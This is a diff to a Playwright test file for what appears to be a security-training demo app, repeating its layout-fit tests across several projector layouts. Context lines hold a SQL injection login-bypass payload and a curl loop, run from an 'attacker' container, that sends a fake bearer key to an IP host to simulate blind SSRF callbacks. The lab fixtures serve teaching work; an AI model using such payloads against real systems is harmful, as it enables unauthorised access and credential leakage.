@@ -4,6 +4,7 @@ import { ORIGINS, compose, inAttacker, resetA10, waitHealthy } from "../stack/he
 import { copyFigure } from "../../presenter/src/content/guide.ts";
 import { loadCatalog } from "../../presenter/src/content/load.ts";
 import { openMailboxInVictim } from "./mailbox.ts";
+import { LAYOUTS, useLayout } from "./victim-cases.ts";
 
 const PAGE = "/v/sqli-auth-bypass";
 const PAYLOAD = "admin' -- -";
@@ -83,8 +84,9 @@ test.describe("variant page", () => {
     expect(await page.frameLocator("iframe[data-victim]").locator("html").evaluate((el) => getComputedStyle(el).colorScheme)).toBe("light");
   });
 
-  for (const [width, height] of [[1280, 800], [1920, 950]] as const) test(`every page of the demo fits the Victim pane at ${width}×${height}, with nothing to scroll`, async ({ page }) => {
+  for (const [width, height] of [[1280, 800], [1920, 950]] as const) for (const layout of LAYOUTS) test(`every page of the demo fits the Victim pane at ${width}×${height}${layout.name}, with nothing to scroll`, async ({ page }) => {
     await page.setViewportSize({ width, height });
+    await useLayout(page, layout.projector);
     await page.goto(`${PAGE}?step=2`);
     // The panel is sticky: scroll it fully into view, as the presenter does on the Demo step.
     await page.evaluate(() => window.scrollTo(0, document.querySelector(".victim-panel")!.getBoundingClientRect().top + window.scrollY - 16));
@@ -422,8 +424,8 @@ for (const [width, height] of [[1280, 800], [1920, 950]] as const) {
 // lesson's own (its path, the worker's curl User-Agent, the Ledgerly key) sent first fill the page to
 // its 20 rows: readable (12 px or more), never sideways, the newest row in view.
 const BLIND_FENCES = LESSONS.find((v) => v.meta.id === "ssrf-blind-callback")!;
-for (const [width, height] of [[1280, 800], [1920, 950]] as const) {
-  test(`Open in Victim on loot/oob shows the callback the import just sent, and fits at ${width}×${height}`, async ({ page }) => {
+for (const [width, height] of [[1280, 800], [1920, 950]] as const) for (const layout of LAYOUTS) {
+  test(`Open in Victim on loot/oob shows the callback the import just sent, and fits at ${width}×${height}${layout.name}`, async ({ page }) => {
     test.setTimeout(120_000);
     await resetA10();
     const seed = await inAttacker([`for i in $(seq 10 28); do curl -s -m 5 -o /dev/null -H 'Authorization: Bearer DEMO-LEDGERLY-API-KEY-NOT-REAL' http://198.51.100.20:8000/oob/vulnerable/NV-2026-00$i.pdf; done`]); // secret-scan:allow (the lesson's fake key)
@@ -432,6 +434,7 @@ for (const [width, height] of [[1280, 800], [1920, 950]] as const) {
     const [user, secret, source] = victim;
     expect(source).toBe("http://198.51.100.20:8000/oob/vulnerable/NV-2026-0042.pdf");
     await page.setViewportSize({ width, height });
+    await useLayout(page, layout.projector);
     await page.goto("/v/ssrf-blind-callback?step=2");
     await page.evaluate(() => window.scrollTo(0, document.querySelector(".victim-panel")!.getBoundingClientRect().top + window.scrollY - 16));
     const frame = page.frameLocator("iframe[data-victim]");
